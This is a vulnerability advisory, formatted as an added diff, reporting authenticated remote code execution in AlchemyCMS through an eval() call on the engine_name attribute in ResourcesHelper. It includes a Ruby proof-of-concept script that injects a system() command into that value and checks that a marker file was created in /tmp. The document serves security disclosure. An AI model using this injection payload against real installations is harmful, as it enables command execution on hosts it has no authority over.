@@ -1,0 +1,37 @@
+AlchemyCMS: Authenticated Remote Code Execution (RCE) via eval injection in ResourcesHelper
+
+### Summary
+A vulnerability was discovered during a manual security audit of the AlchemyCMS source code. The application uses the Ruby `eval()` function to dynamically execute a string provided by the `resource_handler.engine_name` attribute in `Alchemy::ResourcesHelper#resource_url_proxy`.
+
+### Details
+The vulnerability exists in `app/helpers/alchemy/resources_helper.rb` at line 28. The code explicitly bypasses security linting with `# rubocop:disable Security/Eval`, indicating that the use of a dangerous function was known but not properly mitigated. 
+
+Since `engine_name` is sourced from module definitions that can be influenced by administrative configurations, it allows an authenticated attacker to escape the Ruby sandbox and execute arbitrary system commands on the host OS.
+
+But, for this attack to be possible local file access to the alchemy project or the source on a remote server is necessary in order to manipulate the module config file, though.
+
+### PoC (Proof of Concept)
+The following standalone Ruby script demonstrates that the `eval` sink is directly exploitable:
+
+```ruby
+require 'ostruct'
+
+def resource_url_proxy(resource_handler)
+  if resource_handler.engine_name && !resource_handler.engine_name.empty?
+    eval(resource_handler.engine_name)
+  end
+end
+
+# Payload to create a file in /tmp directory
+payload = "system('touch /tmp/alchemy_rce_verified'); 'main_app'"
+handler = OpenStruct.new(engine_name: payload)
+
+resource_url_proxy(handler)
+
+if File.exist?('/tmp/alchemy_rce_verified')
+  puts "RCE Verified: Command executed successfully."
+end
+```
+
+
+<img width="1909" height="885" alt="Screenshot From 2026-01-17 15-49-01" src="https://github.com/user-attachments/assets/07929d46-c839-4d3c-9b74-916bd87819ad" />
